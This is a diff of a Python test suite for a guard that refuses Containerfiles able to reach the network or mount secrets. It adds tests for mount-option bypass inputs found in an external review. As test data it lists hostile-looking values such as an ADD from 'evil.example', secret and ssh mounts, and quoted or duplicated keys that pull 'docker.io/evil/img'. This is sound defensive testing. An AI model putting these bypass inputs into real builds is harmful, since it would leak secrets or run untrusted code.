@@ -526,7 +526,7 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
     def test_a_line_continuation_is_allowed_only_in_the_body_of_the_heredoc_the_committed_files_use(self):
         body = "FROM scratch\nRUN <<'SCRIPT'\nset -eu\nprintf '%s\\n' \\\n    'a' \\\n    'b'\nSCRIPT\nLABEL a=b\n"
         self.assertIsNone(box.containerfile_problem(body.encode()))
-        self.assertIsNone(box.containerfile_problem(body.replace('RUN <<', 'RUN --mount=type=bind,target=/x <<').encode()))
+        self.assertIsNone(box.containerfile_problem(("FROM scratch AS src\n" + body.replace("FROM scratch\n", "FROM scratch\n", 1).replace("RUN <<", "RUN --mount=type=bind,from=src,source=/,target=/ctx,ro <<")).encode()))
         # the terminator ends the body at the first line that is the tag once stripped; what follows is judged as instructions again
         self.assertTrue(box.containerfile_problem(body.replace("SCRIPT\nLABEL", "SCRIPT \nADD https://evil.example/a /a\nLABEL").encode()), 'an instruction after a lenient terminator')
         self.assertTrue(box.containerfile_problem(body.replace("SCRIPT\nLABEL", "SCRIPT\nADD https://evil.example/a /a\nLABEL").encode()))
@@ -586,14 +586,119 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
                 self.assertTrue(box.containerfile_problem(f'FROM scratch AS {name}\nFROM scratch\nCOPY --from={name} /x /y\n'.encode()), name)
         self.assertIsNone(box.containerfile_problem('FROM scratch AS a.b-c_d1\nFROM scratch\nCOPY --from=a.b-c_d1 /x /y\n'.encode()))
 
+    def test_the_external_reviews_mount_bypass_inputs_are_refused(self):
+        """External review S-P2-1 on `RUN --mount`: BuildKit and Buildah read the value as CSV, so quotes, a key given twice and a `--mount` without `=` all hid a secret, ssh or remote mount. Each was admitted."""
+        two = 'FROM scratch\nFROM scratch\n'
+        files = {
+            'quoted whole value': 'FROM scratch\nRUN --mount="type=secret,id=mysec,target=/run/secrets/s" true\n',
+            'quoted ssh': 'FROM scratch\nRUN --mount="type=ssh" true\n',
+            'quoted key': 'FROM scratch\nRUN --mount="type"=secret,id=s true\n',
+            'quoted from': 'FROM scratch\nRUN --mount=type=bind,"from=docker.io/evil/img:latest",target=/x true\n',
+            'quoted in a heredoc RUN': "FROM scratch\nRUN --mount=\"type=secret,id=x\" <<'EOF'\necho hi\nEOF\n",
+            'type twice': 'FROM scratch\nRUN --mount=type=secret,id=s,type=bind true\n',
+            'from twice': two + 'RUN --mount=type=bind,from=docker.io/evil/img:latest,from=0,target=/x true\n',
+            'from twice the other way': two + 'RUN --mount=type=bind,from=0,from=docker.io/evil/img:latest,target=/x true\n',
+            'no equals': 'FROM scratch\nRUN --mount type=secret true\n',
+            'single quotes': "FROM scratch\nRUN --mount='type=secret,id=s' true\n",
+            'a backslash': 'FROM scratch\nRUN --mount=type=bind,target=/a\\,type=secret true\n',
+            'an empty segment': 'FROM scratch\nRUN --mount=type=bind,,target=/x true\n',
+            'a trailing comma': 'FROM scratch\nRUN --mount=type=bind,target=/x, true\n',
+            'a leading comma': 'FROM scratch\nRUN --mount=,type=bind,target=/x true\n',
+            'an empty value': 'FROM scratch\nRUN --mount= true\n',
+            'only the option name': 'FROM scratch\nRUN --mount true\n',
+            'a key without a value': 'FROM scratch\nRUN --mount=type=bind,target true\n',
+            'a key with an empty value': 'FROM scratch\nRUN --mount=type=bind,target= true\n',
+            'a doubled equals': 'FROM scratch\nRUN --mount=type=bind,target==/x true\n',
+            'an unknown key': 'FROM scratch\nRUN --mount=type=bind,target=/x,evil=1 true\n',
+            'a key of another type': 'FROM scratch\nRUN --mount=type=bind,target=/x,id=s true\n',
+            'a tmpfs with a cache key': 'FROM scratch\nRUN --mount=type=tmpfs,target=/x,sharing=locked true\n',
+            'a cache with a tmpfs key': 'FROM scratch\nRUN --mount=type=cache,target=/x,tmpfs-size=1 true\n',
+            'a flag with a value': 'FROM scratch\nRUN --mount=type=bind,target=/x,ro=maybe true\n',
+            'a flag twice': 'FROM scratch\nRUN --mount=type=bind,target=/x,ro,ro true\n',
+            'a flag twice in two forms': 'FROM scratch\nRUN --mount=type=bind,target=/x,ro,ro=true true\n',
+            'a flag and its opposite': 'FROM scratch\nRUN --mount=type=bind,target=/x,ro,rw true\n',
+            'an unknown bare word': 'FROM scratch\nRUN --mount=type=bind,target=/x,evil true\n',
+            'a space inside': 'FROM scratch\nRUN --mount=type=bind, target=/x true\n',
+            'the option in upper case with a quote': 'FROM scratch\nRUN --MOUNT="type=ssh" true\n',
+            'a percent escape': 'FROM scratch\nRUN --mount=type=bind,target=/x%2c%74ype=secret true\n',
+            'a semicolon': 'FROM scratch\nRUN --mount=type=bind;type=secret true\n',
+            'a second mount that is bad': 'FROM scratch\nRUN --mount=type=tmpfs,target=/t --mount=type=ssh true\n',
+            'a repeated type with different case': 'FROM scratch\nRUN --mount=type=bind,TYPE=secret,id=s true\n',
+            'ADD .git in a bracket form': 'FROM scratch\nADD ["repo.git", "/a"]\n',
+            'COPY .git in a bracket form': 'FROM scratch\nCOPY ["repo.git", "/a"]\n',
+            'ADD .git with a quote': 'FROM scratch\nADD "repo.git" /a\n',
+            'ADD .git with a comma': 'FROM scratch\nADD a,repo.git /a\n',
+        }
+        for label, text in files.items():
+            with self.subTest(label):
+                self.assertTrue(box.containerfile_problem(text.encode()), label)
+                self.assertRefused(self.containerfile_build(text), 'Containerfile')
+
+    def test_each_layer_of_the_mount_reader_refuses_with_its_own_reason(self):
+        """The layers back each other up (a quote also makes a key unknown): each is tested on an input only it catches, by its reason."""
+        two = 'FROM scratch AS a\nFROM scratch\n'
+        shape = 'not `type=bind,from=<stage>,source=/,target=/ctx,ro`'
+        for text, reason in ((f'{two}RUN --mount true\n', 'without a value'), (f'{two}RUN --mount= true\n', 'without a value'),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/,target="/ctx",ro true\n', 'outside letters'), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/c\\tx,ro true\n', 'outside letters'),
+                             (f"{two}RUN --mount=type=bind,from=a,source=/,target='/ctx',ro true\n", 'outside letters'), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx%41,ro true\n', 'outside letters'),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/,,target=/ctx,ro true\n', 'empty segment'), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx,ro,\n', 'empty segment'),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx,ro,type=bind true\n', 'twice'), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx,ro,ro true\n', 'twice'),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx,TYPE=bind,ro true\n', 'twice'),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/..,target=/ctx,ro true\n', 'URL or a `..`'), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx/..,ro true\n', 'URL or a `..`'),
+                             (f'{two}RUN --mount=type=cache,id=../../x,target=/ctx true\n', 'URL or a `..`'), (f'{two}RUN --mount=type=bind,from=a,source=http://x/,target=/ctx,ro true\n', 'URL or a `..`'),
+                             (f'{two}RUN --mount=type=cache,target=/c true\n', shape), (f'{two}RUN --mount=type=cache,target=/c,id=pip true\n', shape), (f'{two}RUN --mount=type=tmpfs,target=/t true\n', shape),
+                             (f'{two}RUN --mount=type=secret,id=x true\n', shape), (f'{two}RUN --mount=type=ssh true\n', shape),
+                             (f'{two}RUN --mount=type=bind,from=a,src=/,target=/ctx,ro true\n', shape), (f'{two}RUN --mount=type=bind,from=a,source=/,dst=/ctx,ro true\n', shape),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/,destination=/ctx,ro true\n', shape), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx true\n', shape),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx,rw true\n', shape), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx,ro=true true\n', shape),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx,readonly true\n', shape), (f'{two}RUN --mount=from=a,type=bind,source=/,target=/ctx,ro true\n', shape),
+                             (f'{two}RUN --mount=type=bind,from=a,target=/ctx,source=/,ro true\n', shape), (f'{two}RUN --mount=type=bind,from=a,source=/x,target=/ctx,ro true\n', shape),
+                             (f'{two}RUN --mount=type=bind,from=a,source=/,target=/other,ro true\n', shape), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/CTX,ro true\n', shape),
+                             (f'{two}RUN --mount=type=BIND,from=a,source=/,target=/ctx,ro true\n', shape), (f'{two}RUN --mount=type=bind,from=a,source=/,target=/ctx,ro,bind-propagation=rshared true\n', shape),
+                             (f'{two}RUN --mount=type=bind,source=/,target=/ctx,ro true\n', shape), (f'{two}RUN --mount=type=bind,from=,source=/,target=/ctx,ro true\n', shape),
+                             (f'{two}RUN --mount=type=bind,from=ubuntu,source=/,target=/ctx,ro true\n', 'earlier stage'), (f'{two}RUN --mount=type=bind,from=1,source=/,target=/ctx,ro true\n', 'earlier stage'),
+                             (f'{two}RUN --mount=type=bind,from=a=b,source=/,target=/ctx,ro true\n', 'earlier stage')):
+            with self.subTest(text):
+                self.assertIn(reason, box.containerfile_problem(text.encode()) or '', text)
+
+    def test_exactly_the_committed_mount_is_accepted_and_nothing_else_of_its_kind(self):
+        """The one `--mount` the committed Containerfiles use (the browsers image's Playwright install) is the only one accepted, with the keys in any case; both committed files pass."""
+        two = 'FROM scratch AS a\nFROM scratch\n'
+        exact = 'type=bind,from=a,source=/,target=/ctx,ro'
+        for value in (exact, 'TYPE=bind,FROM=a,SOURCE=/,TARGET=/ctx,RO', 'Type=bind,From=a,Source=/,Target=/ctx,Ro', 'type=bind,from=0,source=/,target=/ctx,ro'):
+            with self.subTest(value):
+                self.assertIsNone(box.containerfile_problem(f'{two}RUN --mount={value} true\n'.encode()), value)
+        self.assertIsNone(box.containerfile_problem(f"{two}RUN --mount={exact} <<'SCRIPT'\ntrue\nSCRIPT\n".encode()))
+        for text in (f'{two}RUN --mount={exact} --mount={exact} true\n', f'{two}RUN --mount={exact} --mount=type=tmpfs,target=/t true\n'):
+            self.assertTrue(box.containerfile_problem(text.encode()), text)         # a second mount is a second option: only the one string is the lane's
+        committed = (DASHBOARD / 'images' / 'Containerfile.browsers').read_text()
+        self.assertEqual([line for line in committed.splitlines() if '--mount' in line], ["RUN --mount=type=bind,from=src,source=/,target=/ctx,ro <<'SCRIPT'"])
+        self.assertFalse([line for line in (DASHBOARD / 'images' / 'Containerfile.userspace').read_text().splitlines() if '--mount' in line])
+        for name in ('Containerfile.userspace', 'Containerfile.browsers'):
+            self.assertIsNone(box.containerfile_problem((DASHBOARD / 'images' / name).read_bytes()), name)
+
+    def test_the_options_of_copy_and_add_are_a_closed_list_with_plain_values(self):
+        """`--from`, `--chmod`, `--chown`, `--link`, `--parents` and `--exclude` have no CSV form: each is a flag or `NAME=value`. A quote or an escape in one is refused, and so is an option nobody listed."""
+        two = 'FROM scratch AS a\nFROM scratch\n'
+        for line in ('COPY --from=a /x /y', 'COPY --chown=1000:1000 /x /y', 'COPY --chmod=755 /x /y', 'COPY --link /x /y', 'COPY --link=true /x /y', 'COPY --parents /x /y', 'COPY --exclude=*.log /x /y',
+                     'COPY --from=a --chown=0:0 --chmod=644 --link /x /y', 'ADD --chown=0:0 /x /y', 'ADD --chmod=644 --link x /y', 'ADD --exclude=tmp x /y'):
+            with self.subTest(line):
+                self.assertIsNone(box.containerfile_problem(f'{two}{line}\n'.encode()), line)
+        for line in ('COPY --from="a" /x /y', "COPY --from='a' /x /y", 'COPY --from=a,0 /x /y', 'COPY --from=a;b /x /y', 'COPY --chown="0:0" /x /y', 'COPY --chmod=7"55" /x /y', "COPY --exclude='x' /x /y",
+                     'COPY --from /x /y', 'COPY --from= /x /y', 'COPY --from=a --from=docker.io/evil/img /x /y', 'COPY --from=docker.io/evil/img --from=a /x /y', 'COPY --evil=1 /x /y', 'COPY --mount=type=ssh /x /y',
+                     'COPY --security=insecure /x /y', 'COPY --unpack /x /y', 'ADD --from=a /x /y', 'ADD --evil /x /y', 'ADD --chown="0:0" /x /y', 'ADD --link=x"y" /x /y', 'ADD --checksum=sha256:0 /x /y',
+                     'ADD --keep-git-dir /x /y', 'COPY --FROM=docker.io/evil/img /x /y', 'COPY --from=Aé /x /y'):
+            with self.subTest(line):
+                self.assertTrue(box.containerfile_problem(f'{two}{line}\n'.encode()), line)
+
     def test_a_numeric_from_is_bounded_by_the_stages_before_it_and_mount_keys_are_read_in_any_case(self):
         two = 'FROM scratch AS a\nFROM scratch AS b\n'
-        for text in (f'{two}COPY --from=0 /x /y\n', f'{two}COPY --from=a /x /y\n', f'{two}COPY --from=A /x /y\n', f'{two}RUN --mount=type=bind,from=0,target=/x true\n',
-                     f'{two}RUN --mount=TYPE=bind,FROM=a,TARGET=/x true\n', f'{two}RUN --mount=Type=cache,Target=/c true\n', f'{two}RUN --mount=type=bind,From=a,target=/x true\n'):
+        for text in (f'{two}COPY --from=0 /x /y\n', f'{two}COPY --from=a /x /y\n', f'{two}COPY --from=A /x /y\n', f'{two}RUN --mount=type=bind,from=0,source=/,target=/ctx,ro true\n',
+                     f'{two}RUN --mount=TYPE=bind,FROM=a,SOURCE=/,TARGET=/ctx,RO true\n', f'{two}RUN --mount=Type=bind,From=a,Source=/,Target=/ctx,ro true\n'):
             with self.subTest(text):
                 self.assertIsNone(box.containerfile_problem(text.encode()), text)
-        for text in (f'{two}COPY --from=1 /x /y\n', f'{two}COPY --from=b /x /y\n', f'{two}COPY --from=2 /x /y\n', f'{two}COPY --from=00001 /x /y\n', f'{two}RUN --mount=type=bind,from=1,target=/x true\n',
-                     f'{two}RUN --mount=TYPE=SSH true\n', f'{two}RUN --mount=Type=Secret,id=x true\n', f'{two}RUN --mount=type=bind,FROM=b,target=/x true\n'):
+        for text in (f'{two}COPY --from=1 /x /y\n', f'{two}COPY --from=b /x /y\n', f'{two}COPY --from=2 /x /y\n', f'{two}COPY --from=00001 /x /y\n', f'{two}RUN --mount=type=bind,from=1,source=/,target=/ctx,ro true\n',
+                     f'{two}RUN --mount=TYPE=SSH true\n', f'{two}RUN --mount=Type=Secret,id=x true\n', f'{two}RUN --mount=type=bind,FROM=b,source=/,target=/ctx,ro true\n'):
             with self.subTest(text):
                 self.assertTrue(box.containerfile_problem(text.encode()), text)
 
@@ -607,7 +712,7 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
             with self.subTest(line):
                 self.assertTrue(box.containerfile_problem(f'{base}{line}\n'.encode()), line)
         for line in ('COPY --from=src /a /a', 'COPY --from=0 /a /a', 'COPY --from=SRC /a /a', 'COPY --chown=0:0 --from=src /a /a', 'COPY a /a',
-                     'RUN --mount=type=bind,from=src,source=/,target=/ctx,ro true', 'RUN --mount=type=cache,target=/c true', 'RUN --mount=type=tmpfs,target=/t true', 'RUN --mount=target=/c,ro true',
+                     'RUN --mount=type=bind,from=src,source=/,target=/ctx,ro true',
                      'RUN --mount=type=bind,from=src,source=/,target=/ctx,ro <<\'SCRIPT\'\ntrue\nSCRIPT'):
             with self.subTest(line):
                 self.assertIsNone(box.containerfile_problem(f'{base}{line}\n'.encode()), line)
@@ -623,7 +728,7 @@ class TheGuardAdmitsNoNetworkButNone(guard_tests.Base):
         self.assertIn('FROM scratch AS src', browsers)
 
     def test_a_containerfile_without_a_forbidden_word_and_with_plain_instructions_is_built(self):
-        for label, text in {'plain': 'FROM scratch\nRUN true\n', 'mount': 'FROM scratch AS src\nFROM scratch\nRUN --mount=type=bind,from=src,source=/a,target=/b,ro true\n',
+        for label, text in {'plain': 'FROM scratch\nRUN true\n', 'mount': 'FROM scratch AS src\nFROM scratch\nRUN --mount=type=bind,from=src,source=/,target=/ctx,ro true\n',
                             'a comment': 'FROM scratch\n# RUN true\nRUN true\n', 'copy': 'FROM scratch AS src\nFROM scratch\nCOPY --from=src /a /b\n',
                             'a label': 'FROM scratch\nLABEL a="b"\n', 'crlf': 'FROM scratch\r\nRUN true\r\n', 'a pinned from': f'FROM {self.PIN}\nRUN true\n'}.items():
             with self.subTest(label):
